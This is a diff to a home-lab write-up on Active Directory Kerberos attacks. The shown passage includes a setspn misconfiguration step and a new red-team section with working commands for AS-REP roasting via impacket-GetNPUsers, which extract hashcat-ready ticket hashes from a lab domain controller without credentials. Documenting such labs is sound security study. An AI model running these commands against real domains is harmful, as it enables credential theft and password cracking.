@@ -23,3 +23,17 @@ To replicate common enterprise misconfigurations, two domain accounts were provi
 2. **Service Principal Name Binding (`svc_sql`):** Registered a Microsoft SQL Server Service Principal Name (SPN) to a standard domain user account, making its password hash retrievable via any authenticated domain user's TGS request:
    ```cmd
    setspn -U -S MSSQLSvc/dc-01.NagLab.local:1433 NagLab\svc_sql
+
+---
+
+## Phase 2: Red-Team Exploitation (MITRE ATT&CK T1558)
+
+### 1. AS-REP Roasting (`T1558.004`)
+Using `impacket-GetNPUsers`, I queried `DC-01` (`10.0.2.3`) for `svc_asrep` without supplying domain credentials and extracted the encrypted TGT material (`$krb5asrep$23$`) in Hashcat-ready format:
+```bash
+echo "svc_asrep" > users.txt
+impacket-GetNPUsers NagLab.local/ -usersfile users.txt -format hashcat -dc-ip 10.0.2.3
+
+
+
+
